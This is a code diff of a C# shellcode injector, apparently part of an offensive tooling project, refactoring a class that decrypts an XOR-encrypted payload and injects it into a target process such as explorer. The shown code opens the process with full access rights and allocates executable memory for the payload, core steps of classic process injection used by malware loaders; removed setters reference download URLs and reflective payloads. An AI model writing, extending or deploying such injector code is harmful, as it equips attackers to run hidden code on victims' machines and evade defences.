@@ -6,7 +6,7 @@ using System.Collections.Generic;
 
 namespace Injection
 {
-    class ProgramKernel32 : IInjectionStrategy
+    class ProgramKernel32 : InjectionStrategyAbstract
     {
         [UnmanagedFunctionPointer(CallingConvention.StdCall)]
         public delegate IntPtr OpenProcessDelegate(uint processAccess, bool bInheritHandle, int processId);
@@ -32,37 +32,15 @@ namespace Injection
         [UnmanagedFunctionPointer(CallingConvention.StdCall)]
         public delegate bool GetExitCodeThreadDelegate(IntPtr hThread, out uint lpExitCode);
         private byte[] payload;
-        public void Inject<T, U>(EncryptedPayload<T,U> encryptedPayload)
+        public override void Inject<T, U>(EncryptedPayload<T,U> encryptedPayload)
         {
             Console.WriteLine("[*] Decrypting payload...");
             this.payload = CustomDecoder.DecryptRollingXORMultiSeed(encryptedPayload.shellcode, encryptedPayload.ivSeed);
             Console.WriteLine($"[+] Payload decrypted successfully. Length: {this.payload.Length} bytes.");
 
         }
-        private string processName = "explorer";
 
-        public void SetProcessName(string processName)
-        {
-            this.processName = processName;
-        }
-
-        public void SetDownloadUrl(string downloadUrl)
-        {
-            // This method is required by the IInjectionStrategy interface but is not used in this class.
-        }
-        public void SetPayloadName(string payloadName)
-        {
-            // This method is required by the IInjectionStrategy interface but is not used in this class.
-        }
-        public void SetPayloadType(string payloadType)
-        {
-            // This method is required by the IInjectionStrategy interface but is not used in this class.
-        }
-        public void SetPayloadReflectionString(string payloadReflectionString)
-        {
-            // This method is required by the IInjectionStrategy interface but is not used in this class.
-        }
-        public void run()
+        public override void run()
         {
             if (this.payload == null || this.payload.Length == 0)
             {
@@ -95,7 +73,12 @@ namespace Injection
                 Console.WriteLine($"{this.processName} process not found.");
                 return;
             }
-            IntPtr hProcess = OpenProcess(0x001F0FFF, false, processes[0].Id);
+            int pid = GetProcessId();
+            if (pid == -1)
+            {
+                return;
+            }
+            IntPtr hProcess = OpenProcess(0x001F0FFF, false, pid);
             
             IntPtr addr = VirtualAllocEx(hProcess, IntPtr.Zero, (uint)this.payload.Length, 0x3000, 0x40);        
             IntPtr outSize;
